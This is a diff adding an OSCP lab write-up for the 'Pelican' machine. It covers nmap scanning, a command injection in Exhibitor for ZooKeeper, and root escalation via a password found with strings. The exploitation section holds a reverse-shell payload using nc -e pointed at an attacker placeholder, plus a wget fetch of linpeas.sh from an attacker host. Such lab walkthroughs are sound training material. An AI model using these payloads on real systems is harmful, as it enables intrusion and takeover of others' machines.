@@ -1,0 +1,153 @@
+# OSCP Write-up: Pelican
+
+## 1. Machine Information
+* **Target IP:** `192.168.x.98`
+* **OS:** Linux
+* **Difficulty:** Intermediate
+* **Attack Summary:** 
+---
+
+## 2. Reconnaissance & Enumeration
+
+### 2.1. Port & Service Scan
+```bash
+nmap -sV -sC -A -T4 --open -p- 192.168.x.98 -oN nmap-192.168.x.98.txt
+```
+```bash
+# Nmap 7.99 scan initiated Tue Oct 20 06:25:25 2026 as: /usr/lib/nmap/nmap --privileged -sV -sC -A -T4 --open -p- -oN nmap-192.168.x.98.txt 192.168.206.98
+Nmap scan report for 192.168.206.98
+Host is up (0.043s latency).
+Not shown: 65526 closed tcp ports (reset)
+PORT      STATE SERVICE     VERSION
+22/tcp    open  ssh         OpenSSH 7.9p1 Debian 10+deb10u2 (protocol 2.0)
+| ssh-hostkey: 
+|   2048 a8:e1:60:68:be:f5:8e:70:70:54:b4:27:ee:9a:7e:7f (RSA)
+|   256 bb:99:9a:45:3f:35:0b:b3:49:e6:cf:11:49:87:8d:94 (ECDSA)
+|_  256 f2:eb:fc:45:d7:e9:80:77:66:a3:93:53:de:00:57:9c (ED25519)
+139/tcp   open  netbios-ssn Samba smbd 3.X - 4.X (workgroup: WORKGROUP)
+445/tcp   open  netbios-ssn Samba smbd 4.9.5-Debian (workgroup: WORKGROUP)
+631/tcp   open  ipp         CUPS 2.2
+|_http-title: Forbidden - CUPS v2.2.10
+| http-methods: 
+|_  Potentially risky methods: PUT
+|_http-server-header: CUPS/2.2 IPP/2.1
+2181/tcp  open  zookeeper   Zookeeper 3.4.6-1569965 (Built on 02/20/2014)
+2222/tcp  open  ssh         OpenSSH 7.9p1 Debian 10+deb10u2 (protocol 2.0)
+| ssh-hostkey: 
+|   2048 a8:e1:60:68:be:f5:8e:70:70:54:b4:27:ee:9a:7e:7f (RSA)
+|   256 bb:99:9a:45:3f:35:0b:b3:49:e6:cf:11:49:87:8d:94 (ECDSA)
+|_  256 f2:eb:fc:45:d7:e9:80:77:66:a3:93:53:de:00:57:9c (ED25519)
+8080/tcp  open  http        Jetty 1.0
+|_http-title: Error 404 Not Found
+|_http-server-header: Jetty(1.0)
+8081/tcp  open  http        nginx 1.14.2
+|_http-server-header: nginx/1.14.2
+|_http-title: Did not follow redirect to http://192.168.206.98:8080/exhibitor/v1/ui/index.html
+39605/tcp open  java-rmi    Java RMI
+Device type: general purpose|router
+Running: Linux 5.X, MikroTik RouterOS 7.X
+OS CPE: cpe:/o:linux:linux_kernel:5 cpe:/o:mikrotik:routeros:7 cpe:/o:linux:linux_kernel:5.6.3
+OS details: Linux 5.0 - 5.14, MikroTik RouterOS 7.2 - 7.5 (Linux 5.6.3)
+Network Distance: 4 hops
+Service Info: Host: PELICAN; OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Host script results:
+| smb-security-mode: 
+|   account_used: guest
+|   authentication_level: user
+|   challenge_response: supported
+|_  message_signing: disabled (dangerous, but default)
+|_clock-skew: mean: 1h19m59s, deviation: 2h18m33s, median: 0s
+| smb-os-discovery: 
+|   OS: Windows 6.1 (Samba 4.9.5-Debian)
+|   Computer name: pelican
+|   NetBIOS computer name: PELICAN\x00
+|   Domain name: \x00
+|   FQDN: pelican
+|_  System time: 2026-10-19T19:25:59-04:00
+| smb2-time: 
+|   date: 2026-10-19T23:25:59
+|_  start_date: N/A
+| smb2-security-mode: 
+|   3.1.1: 
+|_    Message signing enabled but not required
+
+TRACEROUTE (using port 443/tcp)
+HOP RTT      ADDRESS
+1   41.99 ms 192.168.45.1
+2   41.91 ms 192.168.45.254
+3   42.05 ms 192.168.251.1
+4   42.15 ms 192.168.206.98
+
+OS and Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+# Nmap done at Tue Oct 20 06:26:05 2026 -- 1 IP address (1 host up) scanned in 40.60 seconds
+```
+
+## 3. Initial Access (Foothold)
+
+### 3.1. Vulnerability Analysis
+Exhibitor for ZooKeeper v1.0 is vulnerable to command injection through the `java.env script` input, allowing arbitrary OS commands to be executed on the target host.
+
+
+### 3.2. Exploitation
+First, searching for Exhibitor for ZooKeeper vulnerabilities with `searchsploit` reveals:
+```bash
+searchsploit exhibitor
+```
+![Searchsploit Exhibitor results](./assets/1-searchsploit.png)
+
+The vulnerability can be exploited by injecting commands via `$(<command>)` inside the `java.env script` field.
+```bash
+$(/bin/nc -e /bin/sh <Attacker-IP> <Port> &)
+```
+Second, open a listener and execute the command injection payload:
+
+```bash
+rlwrap nc -lvnp <Port>
+```
+![Exploit command injection](./assets/2-command-injection.png)
+
+Successfully established a connection to the target machine:
+![Connection established to target](./assets/3-target-connection.png)
+
+Local.txt value:
+```bash
+cat /home/charles/local.txt && whoami && id && hostname && ip addr show
+```
+![local.txt](./assets/4-local.png)
+
+---
+
+## 4. Privilege Escalation
+
+### 4.1. Local Enumeration
+Download and run `linpeas.sh` on the target machine to perform local enumeration:
+```bash
+wget http://<ATTACKER_IP>:<PORT>/linpeas.sh -O linpeas.sh
+chmod +x linpeas.sh
+./linpeas.sh
+```
+Running `linpeas.sh` reveals a process running as root: `/usr/bin/password-store`
+![Root process password-store found via linpeas](./assets/5-password-store-process.png)
+
+### 4.2. Escalation Path
+Running `strings` on `/usr/bin/password-store` reveals the `root` password:
+
+```bash
+strings /usr/bin/password-store
+```
+![Root password found via strings on password-store](./assets/6-strings-password-store.png)
+
+Switching to root and enter the password `ClogKingpinInning731`
+![Root shell obtained via su](./assets/7-root-shell.png)
+
+---
+
+## 5. Post-Exploitation & Remediation
+
+Proof.txt value:
+```bash
+cat /root/proof.txt && whoami && hostname && ip addr show
+```
+
+![proof](./assets/8-proof.png)
